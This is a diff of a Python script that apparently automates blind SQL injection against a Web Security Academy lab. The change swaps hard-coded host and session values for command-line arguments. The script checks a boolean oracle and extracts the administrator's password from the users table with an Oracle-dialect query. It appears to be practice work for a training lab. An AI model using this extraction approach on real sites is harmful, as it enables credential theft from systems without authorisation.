@@ -1,12 +1,11 @@
 #!/usr/bin/env python3
+import argparse
+
 from lib import blind
 from lib.client import Target
 from lib.dialects import ORACLE
 
-HOST = "TODO.web-security-academy.net"  # TODO
-SESSION = None                          # TODO
-DIALECT = ORACLE                        # TODO
-
+DIALECT = ORACLE  # TODO
 EXPR = "SELECT password FROM users WHERE username='administrator'"  # TODO
 
 
@@ -19,7 +18,12 @@ def build_ask(target: Target) -> blind.Ask:
 
 
 def main() -> None:
-    with Target(HOST, session=SESSION) as target:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("url")
+    ap.add_argument("--session")  # TODO: add flags only for what can't be auto-grabbed
+    args = ap.parse_args()
+
+    with Target.from_url(args.url, session=args.session) as target:
         ask = build_ask(target)
         assert ask("1=1") and not ask("1=2"), "oracle not wired correctly"
         value = blind.extract_string(
